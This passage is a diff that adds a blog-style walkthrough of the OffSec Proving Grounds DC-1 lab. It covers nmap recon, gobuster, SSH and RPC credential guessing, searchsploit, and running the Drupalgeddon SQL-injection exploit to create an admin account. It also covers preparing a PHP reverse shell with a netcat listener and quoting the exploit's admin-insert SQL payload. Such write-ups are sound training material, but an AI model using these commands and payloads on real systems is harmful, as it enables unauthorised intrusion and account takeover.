@@ -1,0 +1,1103 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>OffSec DC-1 - OffSec PG Writeup · Akshit</title>
+<meta name="description" content="OffSec DC-1 (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta name="theme-color" content="#030508">
+<meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://akshitsec.com/writeups/pg-dc-1.html">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://akshitsec.com/writeups/pg-dc-1.html">
+<meta property="og:title" content="OffSec DC-1 - OffSec PG Writeup · Akshit">
+<meta property="og:description" content="OffSec DC-1 (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta property="og:image" content="https://akshitsec.com/assets/img/linkedin-banner.jpg">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="OffSec DC-1 - OffSec PG Writeup · Akshit">
+<meta name="twitter:description" content="OffSec DC-1 (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta name="twitter:image" content="https://akshitsec.com/assets/img/linkedin-banner.jpg">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%236ba3ff'/%3E%3Cpath d='M9 24 16 8l7 16M12 18h8' fill='none' stroke='%23fff' stroke-width='3' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E">
+<link rel="apple-touch-icon" href="/assets/img/apple-touch-icon.png">
+<link rel="manifest" href="/site.webmanifest">
+<link rel="preload" href="../assets/fonts/grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../assets/css/style.css">
+<link rel="stylesheet" href="../assets/css/writeup.css">
+</head>
+<body class="wu-page">
+<a class="skip-link" href="#main-content">Skip to content</a>
+<div class="bg-orbs" aria-hidden="true"><i></i><i></i><i></i><i></i></div>
+<div class="bg-glow" aria-hidden="true"></div>
+<div class="noise" aria-hidden="true"></div>
+
+<header class="topbar scrolled">
+  <div class="wrap">
+    <a class="brand" href="../index.html" aria-label="Akshit - home"><span class="logo">A</span>Akshit</a>
+    <a class="btn-sm wu-back" href="../index.html#writeups">← all writeups</a>
+  </div>
+</header>
+
+<main class="wu-wrap" id="main-content">
+  <header class="wu-head">
+    <p class="eyebrow">OffSec PG · Linux · ~19 min read</p>
+    <h1>OffSec DC-1</h1>
+    <div class="wu-meta"><span class="wu-pill">Linux</span></div>
+    <p class="wu-path">Drupal 7 <span class="arr">→</span> Drupalgeddon2 (CVE-2018-7600) <span class="arr">→</span> reverse shell <span class="arr">→</span> SUID find <span class="arr">→</span> root</p>
+    <div class="tags"><span class="tag">Linux</span><span class="tag">Drupal</span><span class="tag">CVE-2018-7600</span><span class="tag">SUID</span><span class="tag">GTFOBins</span></div>
+    <p class="wu-note">Capture flags are redacted. Lab IPs are on private training VPN ranges.</p>
+  </header>
+
+  <div class="wu-grid">
+    <aside class="wu-toc" aria-label="Contents"><p>contents</p><div class="toc">
+<ul>
+<li><a href="#overview">Overview</a></li>
+<li><a href="#phase-1-reconnaissance">Phase 1 - Reconnaissance</a></li>
+<li><a href="#phase-2-service-enumeration">Phase 2 - Service Enumeration</a></li>
+<li><a href="#phase-3-web-application-exploitation">Phase 3 - Web Application Exploitation</a></li>
+<li><a href="#phase-4-gaining-a-reverse-shell">Phase 4 - Gaining a Reverse Shell</a></li>
+<li><a href="#phase-5-post-exploitation-privilege-escalation">Phase 5 - Post-Exploitation &amp; Privilege Escalation</a></li>
+<li><a href="#summary">Summary</a></li>
+<li><a href="#lessons-learned">Lessons Learned</a></li>
+<li><a href="#tools-used">Tools Used</a></li>
+</ul>
+</div>
+</aside>
+    <article class="wu-body">
+<h2 id="overview">Overview</h2>
+<p><strong>Objective:</strong> Exploit a vulnerable Drupal 7.x web application using Drupalgeddon (SQL Injection) and Drupalgeddon2 (RCE) to gain a foothold, then escalate privileges to root by abusing a SUID <code>find</code> binary.</p>
+<h3 id="learning-objectives">Learning Objectives</h3>
+<ul>
+<li>Perform an nmap scan to identify open ports and services on the target.</li>
+<li>Enumerate the Drupal CMS version and identify vulnerabilities using tools like <code>searchsploit</code>.</li>
+<li>Exploit the Drupalgeddon2 vulnerability (CVE-2018-7600) to gain remote code execution and obtain a reverse shell.</li>
+<li>Perform local enumeration to identify privilege escalation vectors.</li>
+<li>Escalate privileges to root by abusing the SUID permission on the <code>find</code> binary.</li>
+</ul>
+<hr />
+<h2 id="phase-1-reconnaissance">Phase 1 - Reconnaissance</h2>
+<h3 id="11-host-discovery">1.1 Host Discovery</h3>
+<p>Confirmed the target was alive via ICMP ping. A TTL of 61 suggests a Linux host behind one hop.</p>
+<pre><code>└─$ ping 192.168.207.193        
+PING 192.168.207.193 (192.168.207.193) 56(84) bytes of data.
+64 bytes from 192.168.207.193: icmp_seq=1 ttl=61 time=85.1 ms
+64 bytes from 192.168.207.193: icmp_seq=2 ttl=61 time=85.2 ms
+^C
+--- 192.168.207.193 ping statistics ---
+2 packets transmitted, 2 received, 0% packet loss, time 1001ms
+rtt min/avg/max/mdev = 85.087/85.121/85.156/0.034 ms
+
+</code></pre>
+<h3 id="12-port-scan-nmap">1.2 Port Scan (Nmap)</h3>
+<p>Ran a full-port scan with service/version detection:</p>
+<pre><code>nmap -p- 192.168.246.193 --min-rate 10000 -sCV
+
+</code></pre>
+<pre><code class="language-bash">└─$ nmap -p- 192.168.246.193 --min-rate 10000 -sCV
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-07-15 22:23 -0400
+Warning: 192.168.246.193 giving up on port because retransmission cap hit (10).
+Nmap scan report for 192.168.246.193
+Host is up (0.21s latency).
+Not shown: 64056 closed tcp ports (reset), 1475 filtered tcp ports (no-response)
+PORT      STATE SERVICE VERSION
+22/tcp    open  ssh     OpenSSH 6.0p1 Debian 4+deb7u7 (protocol 2.0)
+| ssh-hostkey: 
+|   1024 c4:d6:59:e6:77:4c:22:7a:96:16:60:67:8b:42:48:8f (DSA)
+|   2048 11:82:fe:53:4e:dc:5b:32:7f:44:64:82:75:7d:d0:a0 (RSA)
+|_  256 3d:aa:98:5c:87:af:ea:84:b8:23:68:8d:b9:05:5f:d8 (ECDSA)
+80/tcp    open  http    Apache httpd 2.2.22 ((Debian))
+|_http-title: Welcome to Drupal Site | Drupal Site
+|_http-generator: Drupal 7 (http://drupal.org)
+|_http-server-header: Apache/2.2.22 (Debian)
+| http-robots.txt: 36 disallowed entries (15 shown)
+| /includes/ /misc/ /modules/ /profiles/ /scripts/ 
+| /themes/ /CHANGELOG.txt /cron.php /INSTALL.mysql.txt 
+| /INSTALL.pgsql.txt /INSTALL.sqlite.txt /install.php /INSTALL.txt 
+|_/LICENSE.txt /MAINTAINERS.txt
+111/tcp   open  rpcbind 2-4 (RPC #100000)
+| rpcinfo: 
+|   program version    port/proto  service
+|   100000  2,3,4        111/tcp   rpcbind
+|   100000  2,3,4        111/udp   rpcbind
+|   100000  3,4          111/tcp6  rpcbind
+|   100000  3,4          111/udp6  rpcbind
+|   100024  1          36890/udp6  status
+|   100024  1          50881/tcp   status
+|   100024  1          51191/tcp6  status
+|_  100024  1          58900/udp   status
+50881/tcp open  status  1 (RPC #100024)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 55.81 seconds
+
+</code></pre>
+<p><strong>Summary of open ports:</strong></p>
+<table>
+<thead>
+<tr>
+<th>Port</th>
+<th>Service</th>
+<th>Version</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>22</td>
+<td>SSH</td>
+<td>OpenSSH 6.0p1 Debian</td>
+</tr>
+<tr>
+<td>80</td>
+<td>HTTP</td>
+<td>Apache 2.2.22 - <strong>Drupal 7</strong></td>
+</tr>
+<tr>
+<td>111</td>
+<td>RPCBind</td>
+<td>2-4</td>
+</tr>
+<tr>
+<td>50881</td>
+<td>RPC Status</td>
+<td>1</td>
+</tr>
+</tbody>
+</table>
+<p>Key finding from nmap: The HTTP title reveals <strong>Drupal 7</strong> and <code>robots.txt</code> exposes 36 disallowed entries.</p>
+<hr />
+<h2 id="phase-2-service-enumeration">Phase 2 - Service Enumeration</h2>
+<h3 id="21-ssh-port-22-brute-force-attempt">2.1 SSH (Port 22) - Brute Force Attempt</h3>
+<p>With SSH, the only unauthenticated attack vector is brute force. Nmap scripts are located at:</p>
+<pre><code>/usr/share/nmap/scripts
+
+</code></pre>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 1" src="img/pg-dc-1/01.webp" /></p>
+<p>Ran the <code>ssh-brute</code> script against SSH:</p>
+<pre><code>nmap 192.168.207.193 -p 22 --script=ssh-brute.nse
+
+</code></pre>
+<pre><code>PORT   STATE SERVICE
+22/tcp open  ssh
+| ssh-brute: 
+|   Accounts: No valid accounts found
+|_  Statistics: Performed 2927 guesses in 602 seconds, average tps: 4.8
+
+Nmap done: 1 IP address (1 host up) scanned in 603.46 seconds
+
+</code></pre>
+<p><strong>Result:</strong> No valid credentials found. Moved on.</p>
+<hr />
+<h3 id="22-http-port-80-web-enumeration">2.2 HTTP (Port 80) - Web Enumeration</h3>
+<h4 id="confirming-the-web-application">Confirming the Web Application</h4>
+<p>Nmap already identified the CMS, but confirmed with <code>curl</code>:</p>
+<pre><code>curl -i 192.168.246.193 | grep &quot;Welcome to Drupal Site | Drupal Site&quot;
+
+</code></pre>
+<pre><code>└─$ curl -i 192.168.246.193 | grep &quot;Welcome to Drupal Site | Drupal Site&quot;
+  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  &lt;title&gt;Welcome to Drupal Site | Drupal Site&lt;/title&gt;
+100   7648 100   7648   0      0  27849      0                              0
+
+</code></pre>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 2" src="img/pg-dc-1/02.webp" /></p>
+<p><strong>Confirmed:</strong> Drupal 7 running on Apache 2.2.22.</p>
+<h4 id="robotstxt-analysis">robots.txt Analysis</h4>
+<p>Nmap reported 36 disallowed entries. Retrieved the full <code>robots.txt</code>:</p>
+<pre><code>curl -i 192.168.246.193/robots.txt
+
+</code></pre>
+<pre><code>└─$  curl -i 192.168.246.193/robots.txt
+HTTP/1.1 200 OK
+Date: Thu, 16 Jul 2026 03:09:16 GMT
+Server: Apache/2.2.22 (Debian)
+Last-Modified: Wed, 20 Nov 2013 20:45:59 GMT
+ETag: &quot;252e1-619-4eba1de51afc0&quot;
+Accept-Ranges: bytes
+Content-Length: 1561
+Vary: Accept-Encoding
+Content-Type: text/plain
+
+#
+# robots.txt
+#
+# This file is to prevent the crawling and indexing of certain parts
+# of your site by web crawlers and spiders run by sites like Yahoo!
+# and Google. By telling these &quot;robots&quot; where not to go on your site,
+# you save bandwidth and server resources.
+#
+# This file will be ignored unless it is at the root of your host:
+# Used:    http://example.com/robots.txt
+# Ignored: http://example.com/site/robots.txt
+#
+# For more information about the robots.txt standard, see:
+# http://www.robotstxt.org/wc/robots.html
+#
+# For syntax checking, see:
+# http://www.sxw.org.uk/computing/robots/check.html
+
+User-agent: *
+Crawl-delay: 10
+# Directories
+Disallow: /includes/
+Disallow: /misc/
+Disallow: /modules/
+Disallow: /profiles/
+Disallow: /scripts/
+Disallow: /themes/
+# Files
+Disallow: /CHANGELOG.txt
+Disallow: /cron.php
+Disallow: /INSTALL.mysql.txt
+Disallow: /INSTALL.pgsql.txt
+Disallow: /INSTALL.sqlite.txt
+Disallow: /install.php
+Disallow: /INSTALL.txt
+Disallow: /LICENSE.txt
+Disallow: /MAINTAINERS.txt
+Disallow: /update.php
+Disallow: /UPGRADE.txt
+Disallow: /xmlrpc.php
+# Paths (clean URLs)
+Disallow: /admin/
+Disallow: /comment/reply/
+Disallow: /filter/tips/
+Disallow: /node/add/
+Disallow: /search/
+Disallow: /user/register/
+Disallow: /user/password/
+Disallow: /user/login/
+Disallow: /user/logout/
+# Paths (no clean URLs)
+Disallow: /?q=admin/
+Disallow: /?q=comment/reply/
+Disallow: /?q=filter/tips/
+Disallow: /?q=node/add/
+Disallow: /?q=search/
+Disallow: /?q=user/password/
+Disallow: /?q=user/register/
+Disallow: /?q=user/login/
+Disallow: /?q=user/logout/
+
+</code></pre>
+<h4 id="using-robotstxt-as-a-wordlist-for-gobuster">Using robots.txt as a Wordlist for Gobuster</h4>
+<p>Idea: Convert <code>robots.txt</code> entries into a custom wordlist and brute-force all paths with Gobuster.</p>
+<p>Downloaded <code>robots.txt</code> and cleaned it - removed preamble comments, stripped all <code>Disallow:</code> prefixes using nano's find-and-replace (<code>Ctrl + \</code>):</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 3" src="img/pg-dc-1/03.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 4" src="img/pg-dc-1/04.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 5" src="img/pg-dc-1/05.webp" /></p>
+<p>Ran Gobuster with the cleaned wordlist:</p>
+<pre><code>gobuster dir -u http://192.168.246.193 -w robots.txt
+
+</code></pre>
+<pre><code>└─$ gobuster dir -u http://192.168.246.193 -w robots.txt
+===============================================================
+Gobuster v3.8.2
+by OJ Reeves (@TheColonial) &amp; Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://192.168.246.193
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                robots.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.8.2
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+includes/            (Status: 403) [Size: 292]
+modules/             (Status: 403) [Size: 291]
+misc/                (Status: 403) [Size: 288]
+themes/              (Status: 403) [Size: 290]
+profiles/            (Status: 403) [Size: 292]
+INSTALL.mysql.txt    (Status: 200) [Size: 1451]
+INSTALL.sqlite.txt   (Status: 200) [Size: 1298]
+INSTALL.pgsql.txt    (Status: 200) [Size: 1874]
+LICENSE.txt          (Status: 200) [Size: 18092]
+INSTALL.txt          (Status: 200) [Size: 17861]
+MAINTAINERS.txt      (Status: 200) [Size: 8191]
+install.php          (Status: 200) [Size: 3168]
+UPGRADE.txt          (Status: 200) [Size: 9642]
+xmlrpc.php           (Status: 200) [Size: 42]
+admin/               (Status: 403) [Size: 7740]
+update.php           (Status: 403) [Size: 4098]
+filter/tips/         (Status: 200) [Size: 13395]
+node/add/            (Status: 403) [Size: 7759]
+search/              (Status: 403) [Size: 7584]
+user/password/       (Status: 200) [Size: 7167]
+user/login/          (Status: 200) [Size: 7524]
+user/register/       (Status: 200) [Size: 8180]
+user/logout/         (Status: 403) [Size: 6001]
+cron.php             (Status: 403) [Size: 7596]
+scripts/             (Status: 403) [Size: 291]
+Progress: 40 / 40 (100.00%)
+===============================================================
+Finished
+===============================================================
+
+</code></pre>
+<p>Checked the 200-status endpoints. <code>INSTALL.mysql.txt</code> didn't reveal anything useful:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 6" src="img/pg-dc-1/06.webp" /></p>
+<hr />
+<h3 id="23-rpcbind-port-111-enumeration">2.3 RPCBind (Port 111) - Enumeration</h3>
+<p>Investigated RPCBind to understand what services were registered:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 7" src="img/pg-dc-1/07.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 8" src="img/pg-dc-1/08.webp" /></p>
+<p>Used <code>rpcinfo</code> to enumerate registered RPC programs:</p>
+<pre><code>rpcinfo -p &lt;target-ip&gt;
+
+</code></pre>
+<pre><code>└─$ rpcinfo -p 192.168.246.193
+   program vers proto   port  service
+    100000    4   tcp    111  portmapper
+    100000    3   tcp    111  portmapper
+    100000    2   tcp    111  portmapper
+    100000    4   udp    111  portmapper
+    100000    3   udp    111  portmapper
+    100000    2   udp    111  portmapper
+    100024    1   udp  58900  status
+    100024    1   tcp  50881  status
+
+</code></pre>
+<p>Only <code>portmapper</code> and <code>status</code> - no NFS or other juicy services.</p>
+<p>Attempted <code>rpcclient</code> with default credentials - all refused:</p>
+<pre><code>└─$ rpcclient -U &quot;admin%admin&quot; 192.168.246.193
+Cannot connect to server.  Error was NT_STATUS_CONNECTION_REFUSED
+
+┌──(kali㉿kali)-[~/Desktop]
+└─$ rpcclient -U &quot;root%root&quot; 192.168.246.193
+Cannot connect to server.  Error was NT_STATUS_CONNECTION_REFUSED
+
+┌──(kali㉿kali)-[~/Desktop]
+└─$ rpcclient -U &quot;root%toor&quot; 192.168.246.193
+Cannot connect to server.  Error was NT_STATUS_CONNECTION_REFUSED
+
+┌──(kali㉿kali)-[~/Desktop]
+└─$ rpcclient -U &quot;admin%admin123&quot; 192.168.246.193
+Cannot connect to server.  Error was NT_STATUS_CONNECTION_REFUSED
+
+</code></pre>
+<p>Attempted a raw netcat connection - no response:</p>
+<pre><code>└─$ nc 192.168.246.193 111
+?
+whoami
+
+</code></pre>
+<p><strong>Result:</strong> RPCBind was a dead end. No exploitable services behind it.</p>
+<hr />
+<h2 id="phase-3-web-application-exploitation">Phase 3 - Web Application Exploitation</h2>
+<h3 id="31-browsing-the-drupal-site">3.1 Browsing the Drupal Site</h3>
+<p>Opened the site in a browser:</p>
+<pre><code>http://192.168.207.193/
+
+</code></pre>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 9" src="img/pg-dc-1/09.webp" /></p>
+<p>Found a login page. Tried default credentials <code>admin:admin</code>:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 10" src="img/pg-dc-1/10.webp" /></p>
+<p><strong>Incorrect.</strong> Tried the password reset form - also nothing useful:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 11" src="img/pg-dc-1/11.webp" /></p>
+<p>Used Wappalyzer to confirm the tech stack:</p>
+<p><img loading="lazy" decoding="async" alt="406" src="img/pg-dc-1/12.webp" /></p>
+<p><strong>Confirmed: Drupal 7.</strong></p>
+<h3 id="32-vulnerability-research-searchsploit">3.2 Vulnerability Research - Searchsploit</h3>
+<p>Searched Google for known Drupal 7 vulnerabilities:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 13" src="img/pg-dc-1/13.webp" /></p>
+<p>Locally, used <code>searchsploit</code> to find available exploits:</p>
+<pre><code>searchsploit drupal 7
+
+</code></pre>
+<pre><code class="language-shell">└─$ searchsploit drupal 7
+-------------------------------------------------------------------------------------------------------------------------- ---------------------------------
+ Exploit Title                                                                                                            |  Path
+-------------------------------------------------------------------------------------------------------------------------- ---------------------------------
+Drupal 10.1.2 - web-cache-poisoning-External-service-interaction                                                          | php/webapps/51723.txt
+Drupal 4.1/4.2 - Cross-Site Scripting                                                                                     | php/webapps/22940.txt
+Drupal 4.5.3 &lt; 4.6.1 - Comments PHP Injection                                                                             | php/webapps/1088.pl
+Drupal 4.7 - 'Attachment mod_mime' Remote Command Execution                                                               | php/webapps/1821.php
+Drupal 4.x - URL-Encoded Input HTML Injection                                                                             | php/webapps/27020.txt
+Drupal 5.2 - PHP Zend Hash ation Vector                                                                                   | php/webapps/4510.txt
+Drupal 6.15 - Multiple Persistent Cross-Site Scripting Vulnerabilities                                                    | php/webapps/11060.txt
+Drupal 7.0 &lt; 7.31 - 'Drupalgeddon' SQL Injection (Add Admin User)                                                         | php/webapps/34992.py
+Drupal 7.0 &lt; 7.31 - 'Drupalgeddon' SQL Injection (Admin Session)                                                          | php/webapps/44355.php
+Drupal 7.0 &lt; 7.31 - 'Drupalgeddon' SQL Injection (PoC) (Reset Password) (1)                                               | php/webapps/34984.py
+Drupal 7.0 &lt; 7.31 - 'Drupalgeddon' SQL Injection (PoC) (Reset Password) (2)                                               | php/webapps/34993.php
+Drupal 7.0 &lt; 7.31 - 'Drupalgeddon' SQL Injection (Remote Code Execution)                                                  | php/webapps/35150.php
+Drupal 7.12 - Multiple Vulnerabilities                                                                                    | php/webapps/18564.txt
+Drupal 7.x Module Services - Remote Code Execution                                                                        | php/webapps/41564.php
+Drupal &lt; 4.7.6 - Post Comments Remote Command Execution                                                                   | php/webapps/3313.pl
+Drupal &lt; 5.1 - Post Comments Remote Command Execution                                                                     | php/webapps/3312.pl
+Drupal &lt; 5.22/6.16 - Multiple Vulnerabilities                                                                             | php/webapps/33706.txt
+Drupal &lt; 7.34 - Denial of Service                                                                                         | php/dos/35415.txt
+Drupal &lt; 7.58 - 'Drupalgeddon3' (Authenticated) Remote Code (Metasploit)                                                  | php/webapps/44557.rb
+Drupal &lt; 7.58 - 'Drupalgeddon3' (Authenticated) Remote Code (Metasploit)                                                  | php/webapps/44557.rb
+Drupal &lt; 7.58 - 'Drupalgeddon3' (Authenticated) Remote Code Execution (PoC)                                               | php/webapps/44542.txt
+Drupal &lt; 7.58 / &lt; 8.3.9 / &lt; 8.4.6 / &lt; 8.5.1 - 'Drupalgeddon2' Remote Code Execution                                       | php/webapps/44449.rb
+Drupal &lt; 8.3.9 / &lt; 8.4.6 / &lt; 8.5.1 - 'Drupalgeddon2' Remote Code Execution (Metasploit)                                   | php/remote/44482.rb
+Drupal &lt; 8.3.9 / &lt; 8.4.6 / &lt; 8.5.1 - 'Drupalgeddon2' Remote Code Execution (Metasploit)                                   | php/remote/44482.rb
+Drupal &lt; 8.3.9 / &lt; 8.4.6 / &lt; 8.5.1 - 'Drupalgeddon2' Remote Code Execution (PoC)                                          | php/webapps/44448.py
+Drupal &lt; 8.5.11 / &lt; 8.6.10 - RESTful Web Services unserialize() Remote Command Execution (Metasploit)                     | php/remote/46510.rb
+Drupal &lt; 8.5.11 / &lt; 8.6.10 - RESTful Web Services unserialize() Remote Command Execution (Metasploit)                     | php/remote/46510.rb
+Drupal &lt; 8.6.10 / &lt; 8.5.11 - REST Module Remote Code Execution                                                            | php/webapps/46452.txt
+Drupal &lt; 8.6.9 - REST Module Remote Code Execution                                                                        | php/webapps/46459.py
+Drupal avatar_uploader v7.x-1.0-beta8 - Arbitrary File Disclosure                                                         | php/webapps/44501.txt
+Drupal avatar_uploader v7.x-1.0-beta8 - Cross Site Scripting (XSS)                                                        | php/webapps/50841.txt
+Drupal Module CKEditor &lt; 4.1WYSIWYG (Drupal 6.x/7.x) - Persistent Cross-Site Scripting                                    | php/webapps/25493.txt
+Drupal Module CODER 2.5 - Remote Command Execution (Metasploit)                                                           | php/webapps/40149.rb
+Drupal Module Coder &lt; 7.x-1.3/7.x-2.6 - Remote Code Execution                                                             | php/remote/40144.php
+Drupal Module Cumulus 5.x-1.1/6.x-1.4 - 'tagcloud' Cross-Site Scripting                                                   | php/webapps/35397.txt
+Drupal Module Drag &amp; Drop Gallery 6.x-1.5 - 'upload.php' Arbitrary File Upload                                            | php/webapps/37453.php
+Drupal Module Embedded Media Field/Media 6.x : Video Flotsam/Media: Audio Flotsam - Multiple Vulnerabilities              | php/webapps/35072.txt
+Drupal Module RESTWS 7.x - PHP Remote Code Execution (Metasploit)                                                         | php/remote/40130.rb
+Drupal Module Sections - Cross-Site Scripting                                                                             | php/webapps/10485.txt
+Drupal Module Sections 5.x-1.2/6.x-1.2 - HTML Injection                                                                   | php/webapps/33410.txt
+-------------------------------------------------------------------------------------------------------------------------- ---------------------------------
+Shellcodes: No Results
+
+</code></pre>
+<p><strong>Most relevant exploits for Drupal 7:</strong>
+- <code>34992.py</code> - Drupalgeddon SQL Injection (Add Admin User)
+- <code>44449.rb</code> - Drupalgeddon2 RCE (CVE-2018-7600)
+- <code>35150.php</code> - Drupalgeddon SQLi → RCE</p>
+<hr />
+<h3 id="33-exploit-attempt-1-drupalgeddon-sqli-34992py-admin-user-creation">3.3 Exploit Attempt 1 - Drupalgeddon SQLi (34992.py) - Admin User Creation</h3>
+<p>Downloaded the exploit:</p>
+<pre><code>searchsploit -m php/webapps/34992.py
+
+</code></pre>
+<pre><code>└─$ searchsploit -m php/webapps/34992.py
+  Exploit: Drupal 7.0 &lt; 7.31 - 'Drupalgeddon' SQL Injection (Add Admin User)
+      URL: https://www.exploit-db.com/exploits/34992
+     Path: /usr/share/exploitdb/exploits/php/webapps/34992.py
+    Codes: CVE-2014-3704, OSVDB-113371, SA-CORE-2014-005
+ Verified: True
+File Type: Python script, ASCII text executable, with very long lines (340)
+Copied to: /home/kali/Desktop/34992.py
+
+</code></pre>
+<p><strong>First mistake:</strong> Ran it with Python 3:</p>
+<pre><code>└─$ python3 34992.py
+/home/kali/Desktop/34992.py:155: SyntaxWarning: invalid escape sequence '\ '
+  |   _  \ .----.--.--.-----.---.-|  |   |   _   ||   _   | _   |
+  File &quot;/home/kali/Desktop/34992.py&quot;, line 240
+    print &quot;[!] VULNERABLE!&quot;
+    ^^^^^^^^^^^^^^^^^^^^^^^
+SyntaxError: Missing parentheses in call to 'print'. Did you mean print(...)?
+
+</code></pre>
+<p>The script uses <code>print</code> without parentheses - it's <strong>Python 2</strong>. Ran with <code>python2</code>:</p>
+<pre><code>└─$ python2 34992.py 
+
+                                 Drup4l =&gt; 7.0 &lt;= 7.31 Sql-1nj3ct10n
+                                              Admin 4cc0unt cr3at0r
+
+Usage: 34992.py -t http[s]://TARGET_URL -u USER -p PASS
+
+Options:
+  -h, --help            show this help message and exit
+  -t TARGET, --target=TARGET
+                        Insert URL: http[s]://www.victim.com
+  -u USERNAME, --username=USERNAME
+                        Insert username
+  -p PWD, --pwd=PWD     Insert password
+
+</code></pre>
+<p>Executed the exploit to create an admin user:</p>
+<pre><code>python2 34992.py -t http://192.168.246.193/ -u user -p password
+
+</code></pre>
+<pre><code>└─$  python2 34992.py -t http://192.168.232.193/ -u user -p password
+
+                                 Drup4l =&gt; 7.0 &lt;= 7.31 Sql-1nj3ct10n
+                                              Admin 4cc0unt cr3at0r
+
+[!] VULNERABLE!
+
+[!] Administrator user created!
+
+[*] Login: user
+[*] Pass: password
+[*] Url: http://192.168.232.193//?q=node&amp;destination=node
+
+</code></pre>
+<p><strong>Successfully created admin user</strong> <code>user:password</code> via SQL injection.</p>
+<h3 id="34-exploring-the-drupal-admin-panel">3.4 Exploring the Drupal Admin Panel</h3>
+<p>Logged in with the new admin credentials:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 14" src="img/pg-dc-1/14.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 15" src="img/pg-dc-1/15.webp" /></p>
+<p>Explored the dashboard. Found <code>flag3</code> content:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 16" src="img/pg-dc-1/16.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 17" src="img/pg-dc-1/17.webp" /></p>
+<p>Looked at the admin dashboard and edit options for potential file upload:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 18" src="img/pg-dc-1/18.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 19" src="img/pg-dc-1/19.webp" /></p>
+<p>Found an image upload field:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 20" src="img/pg-dc-1/20.webp" /></p>
+<h4 id="attempted-php-reverse-shell-upload">Attempted PHP Reverse Shell Upload</h4>
+<p>Located the PHP reverse shell on Kali:</p>
+<pre><code>└─$ locate php-reverse-shell.php
+/usr/share/laudanum/php/php-reverse-shell.php
+/usr/share/laudanum/wordpress/templates/php-reverse-shell.php
+/usr/share/webshells/php/php-reverse-shell.php
+
+</code></pre>
+<p>Copied it and configured the callback IP:</p>
+<pre><code>└─$ cp /usr/share/webshells/php/php-reverse-shell.php .
+
+</code></pre>
+<p>Retrieved the tunnel IP:</p>
+<pre><code>└─$ ip a
+13: tun0: &lt;POINTOPOINT,MULTICAST,NOARP,UP,LOWER_UP&gt; mtu 1500 qdisc fq_codel state UNKNOWN group default qlen 500
+    link/none 
+    inet 192.168.45.246/24 brd 192.168.45.255 scope global tun0
+       valid_lft forever preferred_lft forever
+    inet6 fe80::69dc:37b8:8e42:e28e/64 scope link stable-privacy proto kernel_ll 
+       valid_lft forever preferred_lft forever
+
+</code></pre>
+<p>Edited the reverse shell IP to <code>192.168.45.246</code> and started a listener:</p>
+<pre><code>nc -nvlp 1234   
+
+</code></pre>
+<p><strong>Upload failed</strong> - Drupal blocked the <code>.php</code> extension:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 21" src="img/pg-dc-1/21.webp" /></p>
+<p>Explored other admin options but found no further upload vectors:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 22" src="img/pg-dc-1/22.webp" /></p>
+<hr />
+<h3 id="35-understanding-the-drupalgeddon-sql-injection-deep-dive">3.5 Understanding the Drupalgeddon SQL Injection (Deep Dive)</h3>
+<p>Opened the exploit source to understand the injection mechanism:</p>
+<pre><code>gedit 34992.py 
+
+</code></pre>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 23" src="img/pg-dc-1/23.webp" /></p>
+<p>The core payload from the exploit:</p>
+<pre><code class="language-python"># Add new user:
+# insert into users (status, uid, name, pass) SELECT 1, MAX(uid)+1, 'admin', '$S$DkIkdKLIvRK0iVHm99X7B/M8QC17E1Tp/kMOd1Ie8V/PgWjtAZld' FROM users
+#
+# Set administrator permission (rid = 3):
+# insert into users_roles (uid, rid) VALUES ((SELECT uid FROM users WHERE name = 'admin'), 3)
+#
